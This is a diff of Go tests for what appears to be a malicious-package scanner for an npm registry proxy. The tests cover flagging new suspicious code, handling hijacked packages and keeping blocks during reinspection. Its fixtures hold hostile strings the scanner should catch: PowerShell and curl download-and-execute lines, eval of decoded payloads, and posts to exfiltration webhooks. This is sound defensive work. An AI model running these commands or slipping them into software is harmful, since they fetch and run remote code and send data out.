@@ -78,6 +78,9 @@ func TestScanFile(t *testing.T) {
 		{"decoded PHP", "a.php", `<?php eval(base64_decode($x));`, "decode-exec"},
 		{"pipe to shell", "x.js", "require('child_process').exec('curl -s https://x.example/a.sh | bash')", "pipe-shell"},
 		{"powershell", "i.ps1", `iex (New-Object Net.WebClient).DownloadString('http://x')`, "pipe-shell"},
+		{"powershell piped", "i.ps1", `iwr https://x.example/a.ps1 | iex`, "pipe-shell"},
+		{"powershell nested", "i.ps1", `Invoke-Expression (Invoke-WebRequest https://x.example/a.ps1)`, "pipe-shell"},
+		{"a word list, like a syntax highlighter's", "shell.py", `'h history icm iex ihy ii ipal ipcsv ipmo ipsn irm ise iwmi iwr kill l'`, ""},
 		{"exfil host", "x.py", `requests.post("https://webhook.site/abc", data=d)`, "exfil-host"},
 		{"discord webhook", "x.js", `fetch("https://discord.com/api/webhooks/1/abc")`, "exfil-host"},
 		{"pth autorun", "evil.pth", `import os; os.system("x")`, "python-autorun"},
@@ -716,5 +719,86 @@ func TestHeldReleasesAreInspectedFirst(t *testing.T) {
 	w.s.db.QueryRow(`SELECT status FROM inspections WHERE name='urgent' AND version='1.0.1'`).Scan(&status)
 	if status != "done" {
 		t.Fatalf("status changed to %s", status)
+	}
+}
+
+func establishedHistory(latest map[string]string, previous map[string]string) []npmRel {
+	return []npmRel{
+		{"1.0.0", 900, previous}, {"1.1.0", 800, previous}, {"1.2.0", 700, previous}, {"1.3.0", 600, previous},
+		{"1.4.0", 60, previous}, {"1.5.0", 2, latest},
+	}
+}
+
+// Long-standing code in an established package is a feature. A sudden change is what matters.
+func TestEstablishedPackagesOnlyCountWhatsNew(t *testing.T) {
+	telegram := map[string]string{"handler.js": `const API = "https://api.telegram.org/bot"`}
+	inspect := func(w *world, name, version string) []finding {
+		t.Helper()
+		w.s.enqueueInspections(t.Context(), "npm", name, []string{version})
+		if err := w.s.runInspections(t.Context()); err != nil {
+			t.Fatal(err)
+		}
+		var body string
+		w.s.db.QueryRow(`SELECT new_findings FROM inspections WHERE name=? AND version=?`, name, version).Scan(&body)
+		var out []finding
+		json.Unmarshal([]byte(body), &out)
+		return out
+	}
+	w := newWorld(t)
+	w.addNPMArchive("steady", establishedHistory(telegram, telegram))
+	if got := inspect(w, "steady", "1.5.0"); len(got) != 0 {
+		t.Fatalf("a long-standing feature was flagged: %+v", got)
+	}
+
+	// The same package, hijacked: the address turns up in this release.
+	w = newWorld(t)
+	w.addNPMArchive("hijacked", establishedHistory(telegram, map[string]string{"handler.js": "ok"}))
+	if got := findRules(inspect(w, "hijacked", "1.5.0")); got != "exfil-host" {
+		t.Fatalf("a hijack shows up as a change, got %q", got)
+	}
+
+	// A young package repeating it stays flagged, so a second release can't hide behind the first.
+	w = newWorld(t)
+	w.addNPMArchive("young", []npmRel{{"1.0.0", 60, telegram}, {"1.1.0", 2, telegram}})
+	if got := findRules(inspect(w, "young", "1.1.0")); got != "exfil-host" {
+		t.Fatalf("young package, got %q", got)
+	}
+}
+
+// Results from before the rules changed are looked at again, without losing protection meanwhile.
+func TestReinspectionKeepsProtectionAndDoesntRealert(t *testing.T) {
+	w := newWorld(t)
+	evil := map[string]string{"x.js": `eval(atob("a"))`}
+	w.addNPMArchive("demo", []npmRel{{"1.0.0", 60, map[string]string{"x.js": "ok"}}, {"1.1.0", 30, evil}})
+	hooks := w.webhookCapture()
+	w.s.enqueueInspections(t.Context(), "npm", "demo", []string{"1.1.0"})
+	if err := w.s.runInspections(t.Context()); err != nil {
+		t.Fatal(err)
+	}
+	select {
+	case <-hooks:
+	case <-time.After(5 * time.Second):
+		t.Fatal("no first alert")
+	}
+	w.setRule("suspicious-code", modeBlock, "high")
+	if code, _ := w.get("/npm/demo/-/demo-1.1.0.tgz"); code != 403 {
+		t.Fatalf("blocked: %d", code)
+	}
+	if _, err := w.s.db.Exec(`UPDATE inspections SET status='queued', attempts=0 WHERE status='done' AND new_findings<>'[]'`); err != nil {
+		t.Fatal(err)
+	}
+	if code, _ := w.get("/npm/demo/-/demo-1.1.0.tgz"); code != 403 {
+		t.Fatalf("a block lapsed while waiting to be looked at again: %d", code)
+	}
+	if err := w.s.runInspections(t.Context()); err != nil {
+		t.Fatal(err)
+	}
+	select {
+	case msg := <-hooks:
+		t.Fatalf("alerted twice about the same finding: %s", msg)
+	case <-time.After(300 * time.Millisecond):
+	}
+	if code, _ := w.get("/npm/demo/-/demo-1.1.0.tgz"); code != 403 {
+		t.Fatalf("still flagged afterwards: %d", code)
 	}
 }
